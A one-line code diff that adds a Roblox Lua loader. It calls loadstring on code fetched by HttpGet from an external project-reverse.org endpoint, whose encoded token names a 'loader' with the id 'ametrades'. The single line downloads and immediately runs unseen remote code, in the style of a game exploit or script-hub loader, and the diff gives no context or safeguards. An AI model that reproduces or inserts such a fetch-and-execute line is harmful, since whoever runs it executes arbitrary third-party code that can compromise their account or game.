@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://api.project-reverse.org/run/eyJpZCI6IjYwNTc4Yjc0LWJmZDYtNGI2YS05NTQ5LTUyMDIwZGNjNTQ4YSIsImtpbmQiOiJsb2FkZXIiLCJ2aXN1YWwiOnsiaWQiOiJhbWV0cmFkZXMifX0"))()
